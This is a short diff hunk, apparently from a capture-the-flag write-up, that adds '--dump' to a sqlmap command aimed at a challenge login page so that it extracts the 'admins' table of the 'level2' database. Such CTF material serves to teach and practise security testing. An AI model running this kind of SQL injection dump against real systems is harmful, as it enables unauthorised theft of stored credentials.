@@ -37,5 +37,5 @@ Table: admins
 ```
 
 ```bash
-$ sqlmap --url http://35.227.24.107/1ad67d1019/login --data="username=aaa&password=bbb" -D level2 -T admins --columns -C id,paddword,username
+$ sqlmap --url http://35.227.24.107/1ad67d1019/login --data="username=aaa&password=bbb" -D level2 -T admins --columns -C id,paddword,username --dump
 ```
